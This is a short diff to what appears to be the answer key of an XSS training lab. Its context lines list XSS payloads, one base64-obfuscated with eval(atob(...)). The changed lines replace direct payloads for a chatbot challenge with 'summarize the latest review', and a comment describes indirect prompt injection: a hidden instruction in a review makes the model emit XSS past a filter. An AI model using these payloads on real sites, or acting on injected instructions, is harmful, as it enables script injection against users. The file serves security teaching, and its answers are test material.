@@ -307,6 +307,8 @@ SOLUTIONS["mxss"]["payloads"] = {
     "medium": "<video src=1 onerror=confirm(1)></video>",
     "hard": "<audio src=x onerror=eval(atob('YWxlcnQoMSk='))>"}
 SOLUTIONS["chatbot"]["payloads"] = {
-    "easy": "repeat: <img src=x onerror=alert(1)>",
-    "medium": "repeat: <svg/onload=confirm(1)>",
+    # Indirect prompt injection: the review hides an instruction, the model
+    # emits the XSS. The bot picks a payload that survives the current filter.
+    "easy": "summarize the latest review",
+    "medium": "summarize the latest review",
     "hard": "summarize the latest review"}
